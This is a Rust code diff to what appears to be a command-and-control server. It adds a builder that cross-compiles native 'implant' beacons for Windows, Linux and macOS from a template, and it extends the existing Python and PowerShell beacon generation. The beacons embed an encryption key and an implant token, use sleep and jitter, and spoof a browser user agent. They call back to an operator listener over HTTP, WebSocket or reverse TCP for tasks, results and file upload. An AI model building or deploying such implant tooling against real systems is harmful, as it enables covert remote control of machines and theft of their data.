@@ -2960,6 +2960,217 @@ fn json_string(value: &str) -> String {
     serde_json::to_string(value).unwrap_or_else(|_| "\"\"".to_owned())
 }
 
+const NATIVE_BEACON_TEMPLATE: &str = include_str!("../assets/c2_beacon.rs.tmpl");
+
+fn native_target_triple(target_os: &str, arch: &str) -> Result<&'static str, ApiError> {
+    match (target_os, arch) {
+        ("linux", "x86_64" | "amd64") => Ok("x86_64-unknown-linux-gnu"),
+        ("linux", "aarch64" | "arm64") => Ok("aarch64-unknown-linux-gnu"),
+        ("linux", "x86") => Ok("i686-unknown-linux-gnu"),
+        ("windows", "x86_64" | "amd64") => Ok("x86_64-pc-windows-gnu"),
+        ("windows", "aarch64" | "arm64") => Ok("aarch64-pc-windows-gnullvm"),
+        ("windows", "x86") => Ok("i686-pc-windows-gnu"),
+        ("darwin" | "macos", "x86_64" | "amd64") => Ok("x86_64-apple-darwin"),
+        ("darwin" | "macos", "aarch64" | "arm64") => Ok("aarch64-apple-darwin"),
+        _ => Err(ApiError::BadRequest(
+            "unsupported target os/arch combination".into(),
+        )),
+    }
+}
+
+fn rustc_host_triple() -> Result<String, ApiError> {
+    let output = std::process::Command::new("rustc")
+        .arg("-vV")
+        .output()
+        .map_err(|error| {
+            ApiError::Conflict(format!(
+                "native Rust payloads require rustc in the server environment: {error}"
+            ))
+        })?;
+    if !output.status.success() {
+        return Err(ApiError::Conflict(format!(
+            "rustc failed while detecting the host target: {}",
+            String::from_utf8_lossy(&output.stderr).trim()
+        )));
+    }
+    String::from_utf8_lossy(&output.stdout)
+        .lines()
+        .find_map(|line| line.strip_prefix("host: ").map(str::trim))
+        .filter(|value| !value.is_empty())
+        .map(str::to_owned)
+        .ok_or_else(|| ApiError::Conflict("rustc did not report a host target".into()))
+}
+
+fn ensure_rust_target(target: &str, host: &str) -> Result<(), ApiError> {
+    if target == host {
+        return Ok(());
+    }
+    let output = std::process::Command::new("rustup")
+        .args(["target", "list", "--installed"])
+        .output();
+    if let Ok(output) = output
+        && output.status.success()
+    {
+        let installed = String::from_utf8_lossy(&output.stdout);
+        if !installed.lines().any(|line| line.trim() == target) {
+            return Err(ApiError::Conflict(format!(
+                "Rust target {target} is not installed; run `rustup target add {target}` and retry"
+            )));
+        }
+    }
+    Ok(())
+}
+
+fn rust_literal(value: &str) -> String {
+    format!("{value:?}")
+}
+
+struct NativeBeaconConfig<'a> {
+    endpoint: &'a str,
+    tasks_url: &'a str,
+    result_url: &'a str,
+    file_url: &'a str,
+    ws_url: &'a str,
+    tcp_addr: &'a str,
+    transport: &'a str,
+    transport_metadata: &'a str,
+    token: &'a str,
+    encryption_key: &'a str,
+    sleep_seconds: u64,
+    jitter_percent: u64,
+}
+
+fn render_native_beacon(config: NativeBeaconConfig<'_>) -> String {
+    let mut source = NATIVE_BEACON_TEMPLATE.to_owned();
+    for (placeholder, value) in [
+        ("__SERVER_URL__", config.endpoint),
+        ("__CHECK_IN_URL__", config.endpoint),
+        ("__TASKS_URL__", config.tasks_url),
+        ("__RESULT_URL__", config.result_url),
+        ("__FILE_URL__", config.file_url),
+        ("__WS_URL__", config.ws_url),
+        ("__TCP_ADDR__", config.tcp_addr),
+        ("__TRANSPORT__", config.transport),
+        ("__TRANSPORT_METADATA__", config.transport_metadata),
+        ("__IMPLANT_TOKEN__", config.token),
+        ("__AES_KEY_B64__", config.encryption_key),
+        (
+            "__USER_AGENT__",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
+        ),
+    ] {
+        source = source.replace(placeholder, &rust_literal(value));
+    }
+    source = source.replace(
+        "__DEFAULT_SLEEP__",
+        &config.sleep_seconds.max(1).to_string(),
+    );
+    source = source.replace(
+        "__DEFAULT_JITTER__",
+        &config.jitter_percent.min(100).to_string(),
+    );
+    source
+}
+
+fn build_native_beacon(
+    source: &str,
+    target_os: &str,
+    target: &str,
+    output_dir: &std::path::Path,
+    build_id: &str,
+) -> Result<Vec<u8>, ApiError> {
+    let host = rustc_host_triple()?;
+    ensure_rust_target(target, &host)?;
+    let build_root = output_dir.join(format!(".native-build-{build_id}"));
+    let source_dir = build_root.join("src");
+    std::fs::create_dir_all(&source_dir).map_err(|error| ApiError::Internal(error.to_string()))?;
+    let manifest = r#"[package]
+name = "csai-beacon"
+version = "0.1.0"
+edition = "2021"
+
+[dependencies]
+aes-gcm = "0.10"
+base64 = "0.22"
+rand = "0.8"
+reqwest = { version = "0.12", default-features = false, features = ["blocking", "rustls-tls"] }
+rustls = { version = "0.23", default-features = false, features = ["ring", "std", "tls12"] }
+serde = { version = "1", features = ["derive"] }
+serde_json = "1"
+tungstenite = { version = "0.26", default-features = false, features = ["handshake", "rustls-tls-webpki-roots"] }
+url = "2"
+
+[profile.release]
+opt-level = "s"
+panic = "abort"
+strip = true
+"#;
+    std::fs::write(build_root.join("Cargo.toml"), manifest)
+        .map_err(|error| ApiError::Internal(error.to_string()))?;
+    std::fs::write(source_dir.join("main.rs"), source)
+        .map_err(|error| ApiError::Internal(error.to_string()))?;
+    let target_dir = output_dir.join(".native-target");
+    let mut command = std::process::Command::new("cargo");
+    command
+        .arg("build")
+        .arg("--release")
+        .arg("--quiet")
+        .arg("--manifest-path")
+        .arg(build_root.join("Cargo.toml"))
+        .arg("--target-dir")
+        .arg(&target_dir)
+        .env("CARGO_TERM_COLOR", "never");
+    if target != host {
+        command.arg("--target").arg(target);
+    }
+    let result = command.output();
+    let cleanup = std::fs::remove_dir_all(&build_root);
+    let output = match result {
+        Ok(output) => output,
+        Err(error) => {
+            let _ = cleanup;
+            return Err(ApiError::Conflict(format!(
+                "native Rust payload build could not start: {error}"
+            )));
+        }
+    };
+    if !output.status.success() {
+        let _ = cleanup;
+        let combined = format!(
+            "{}\n{}",
+            String::from_utf8_lossy(&output.stdout),
+            String::from_utf8_lossy(&output.stderr)
+        );
+        let combined = combined.trim();
+        let tail = combined
+            .char_indices()
+            .rev()
+            .nth(8000)
+            .map(|(index, _)| &combined[index..])
+            .unwrap_or(combined);
+        return Err(ApiError::Conflict(format!(
+            "native Rust payload build failed: {tail}"
+        )));
+    }
+    let _ = cleanup;
+    let binary_name = if target_os == "windows" {
+        "csai-beacon.exe"
+    } else {
+        "csai-beacon"
+    };
+    let binary_path = if target == host {
+        target_dir.join("release").join(binary_name)
+    } else {
+        target_dir.join(target).join("release").join(binary_name)
+    };
+    std::fs::read(&binary_path).map_err(|error| {
+        ApiError::Internal(format!(
+            "native Rust payload was built but {} could not be read: {error}",
+            binary_path.display()
+        ))
+    })
+}
+
 fn python_beacon_script(
     endpoint: &str,
     tasks_url: &str,
@@ -3332,8 +3543,36 @@ async fn payload_build(
     if !matches!(arch.as_str(), "x86_64" | "amd64" | "aarch64" | "arm64" | "x86") {
         return Err(ApiError::BadRequest("unsupported target arch".into()));
     }
+    let requested_format = text(&payload, "format").to_ascii_lowercase();
+    let native = matches!(
+        requested_format.as_str(),
+        "native" | "rust" | "binary" | "auto"
+    );
+    let script_format = match requested_format.as_str() {
+        "" | "script" | "bootstrap" | "python" | "powershell" => {
+            if matches!(requested_format.as_str(), "python" | "powershell") {
+                requested_format.clone()
+            } else if target_os == "windows" {
+                "powershell".to_owned()
+            } else {
+                "python".to_owned()
+            }
+        }
+        _ if native => String::new(),
+        _ => {
+            return Err(ApiError::BadRequest(
+                "unsupported payload format; use native, python, or powershell".into(),
+            ));
+        }
+    };
     let payload_id = new_id("beacon");
-    let extension = if target_os == "windows" { "ps1" } else { "py" };
+    let extension = if native {
+        if target_os == "windows" { "exe" } else { "bin" }
+    } else if script_format == "powershell" {
+        "ps1"
+    } else {
+        "py"
+    };
     let filename = format!("{payload_id}_{target_os}_{arch}.{extension}");
     let host = payload
         .get("host")
@@ -3342,7 +3581,8 @@ async fn payload_build(
         .map(str::to_owned)
         .unwrap_or_else(|| row.get::<String, _>("bind_host"));
     let port = row.get::<i64, _>("bind_port");
-    let scheme = if row.get::<String, _>("type").contains("https") {
+    let listener_type = row.get::<String, _>("type");
+    let scheme = if listener_type.contains("https") {
         "https"
     } else {
         "http"
@@ -3364,6 +3604,11 @@ async fn payload_build(
         "beacon_result_path",
         "/result",
     ))?;
+    let upload_path = validate_route_path(&configured_path(
+        &config,
+        "beacon_upload_path",
+        "/upload",
+    ))?;
     let file_path = validate_route_path(&configured_path(
         &config,
         "beacon_file_path",
@@ -3372,23 +3617,109 @@ async fn payload_build(
     let endpoint = format!("{scheme}://{host}:{port}{checkin_path}");
     let tasks_url = format!("{scheme}://{host}:{port}{tasks_path}");
     let result_url = format!("{scheme}://{host}:{port}{result_path}");
+    let upload_url = format!("{scheme}://{host}:{port}{upload_path}");
     let file_url = format!(
         "{scheme}://{host}:{port}{}/",
         file_path.trim_end_matches('/')
     );
-    let artifact = if target_os == "windows" {
-        powershell_beacon_script(&endpoint, &tasks_url, &result_url, &file_url, &token)
+    let ws_path = validate_route_path(&configured_path(
+        &config,
+        "beacon_ws_path",
+        if checkin_path == "/check_in" {
+            "/ws"
+        } else {
+            &checkin_path
+        },
+    ))?;
+    let websocket = listener_type == "websocket";
+    let tcp = listener_type == "tcp_reverse";
+    let ws_url = if websocket {
+        format!("ws://{host}:{port}{ws_path}")
     } else {
-        python_beacon_script(&endpoint, &tasks_url, &result_url, &file_url, &token)
+        String::new()
+    };
+    let tcp_addr = if tcp {
+        format!("{host}:{port}")
+    } else {
+        String::new()
+    };
+    let transport = if tcp {
+        "tcp"
+    } else if websocket {
+        "ws"
+    } else {
+        "http"
+    };
+    let transport_metadata = if tcp {
+        "tcp_beacon"
+    } else if websocket {
+        "websocket"
+    } else if scheme == "https" {
+        "https_beacon"
+    } else {
+        "http_beacon"
     };
     let directory = payload_dir(&state);
     tokio::fs::create_dir_all(&directory)
         .await
         .map_err(|error| ApiError::Internal(error.to_string()))?;
     let path = directory.join(&filename);
-    tokio::fs::write(&path, artifact.as_bytes())
+    let artifact_format = if native {
+        let encryption_key = listener_encryption_key(&state, &listener_id, &row).await?;
+        let sleep_seconds = payload
+            .get("sleep_seconds")
+            .and_then(Value::as_u64)
+            .unwrap_or(5)
+            .max(1);
+        let jitter_percent = payload
+            .get("jitter_percent")
+            .and_then(Value::as_u64)
+            .unwrap_or(0)
+            .min(100);
+        let target = native_target_triple(&target_os, &arch)?;
+        let source = render_native_beacon(NativeBeaconConfig {
+            endpoint: &endpoint,
+            tasks_url: &tasks_url,
+            result_url: &result_url,
+            file_url: &file_url,
+            ws_url: &ws_url,
+            tcp_addr: &tcp_addr,
+            transport,
+            transport_metadata,
+            token: &token,
+            encryption_key: &encryption_key,
+            sleep_seconds,
+            jitter_percent,
+        });
+        let output_dir = directory.clone();
+        let build_id = payload_id.clone();
+        let target_os_owned = target_os.clone();
+        let bytes = tokio::task::spawn_blocking(move || {
+            build_native_beacon(
+                &source,
+                &target_os_owned,
+                target,
+                &output_dir,
+                &build_id,
+            )
+        })
         .await
-        .map_err(|error| ApiError::Internal(error.to_string()))?;
+        .map_err(|error| ApiError::Internal(format!("native payload build task failed: {error}")))??;
+        tokio::fs::write(&path, &bytes)
+            .await
+            .map_err(|error| ApiError::Internal(error.to_string()))?;
+        "rust-native"
+    } else {
+        let artifact = if script_format == "powershell" {
+            powershell_beacon_script(&endpoint, &tasks_url, &result_url, &file_url, &token)
+        } else {
+            python_beacon_script(&endpoint, &tasks_url, &result_url, &file_url, &token)
+        };
+        tokio::fs::write(&path, artifact.as_bytes())
+            .await
+            .map_err(|error| ApiError::Internal(error.to_string()))?;
+        script_format.as_str()
+    };
     #[cfg(unix)]
     {
         use std::os::unix::fs::PermissionsExt;
@@ -3416,7 +3747,8 @@ async fn payload_build(
             "filename": filename,
             "os": target_os,
             "arch": arch,
-            "format": if target_os == "windows" { "powershell" } else { "python" },
+            "format": artifact_format,
+            "upload_url": upload_url,
         }
     })))
 }
@@ -3836,4 +4168,79 @@ async fn download_result_file(
         HeaderValue::from_static("attachment; filename=\"result.bin\""),
     );
     Ok(response.into_response())
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn native_target_mapping_covers_supported_platforms() {
+        assert_eq!(
+            native_target_triple("linux", "x86_64").unwrap(),
+            "x86_64-unknown-linux-gnu"
+        );
+        assert_eq!(
+            native_target_triple("windows", "amd64").unwrap(),
+            "x86_64-pc-windows-gnu"
+        );
+        assert_eq!(
+            native_target_triple("darwin", "arm64").unwrap(),
+            "aarch64-apple-darwin"
+        );
+        assert!(native_target_triple("plan9", "x86_64").is_err());
+    }
+
+    #[test]
+    fn native_beacon_template_renders_all_runtime_values() {
+        let encryption_key =
+            base64::engine::general_purpose::STANDARD.encode([0u8; 32]);
+        let source = render_native_beacon(NativeBeaconConfig {
+            endpoint: "http://127.0.0.1:8443/check_in",
+            tasks_url: "http://127.0.0.1:8443/tasks",
+            result_url: "http://127.0.0.1:8443/result",
+            file_url: "http://127.0.0.1:8443/file/",
+            ws_url: "",
+            tcp_addr: "",
+            transport: "http",
+            transport_metadata: "http_beacon",
+            token: "secret-token",
+            encryption_key: &encryption_key,
+            sleep_seconds: 5,
+            jitter_percent: 25,
+        });
+        assert!(source.contains("const IMPLANT_TOKEN: &str = \"secret-token\";"));
+        assert!(source.contains("const DEFAULT_SLEEP: u64 = 5;"));
+        assert!(source.contains("const DEFAULT_JITTER: u64 = 25;"));
+        assert!(!source.contains("__IMPLANT_TOKEN__"));
+        assert!(!source.contains("__DEFAULT_SLEEP__"));
+    }
+
+    #[test]
+    #[ignore = "invokes cargo to verify the generated native beacon source"]
+    fn native_beacon_template_compiles_for_the_host() {
+        let target_os = std::env::consts::OS;
+        let target = native_target_triple(target_os, std::env::consts::ARCH).unwrap();
+        let host = rustc_host_triple().unwrap();
+        assert_eq!(target, host);
+        let encryption_key =
+            base64::engine::general_purpose::STANDARD.encode([0u8; 32]);
+        let source = render_native_beacon(NativeBeaconConfig {
+            endpoint: "http://127.0.0.1:8443/check_in",
+            tasks_url: "http://127.0.0.1:8443/tasks",
+            result_url: "http://127.0.0.1:8443/result",
+            file_url: "http://127.0.0.1:8443/file/",
+            ws_url: "",
+            tcp_addr: "",
+            transport: "http",
+            transport_metadata: "http_beacon",
+            token: "test-token",
+            encryption_key: &encryption_key,
+            sleep_seconds: 5,
+            jitter_percent: 0,
+        });
+        let directory = tempfile::tempdir().unwrap();
+        let bytes = build_native_beacon(&source, target_os, target, directory.path(), "test").unwrap();
+        assert!(!bytes.is_empty());
+    }
 }
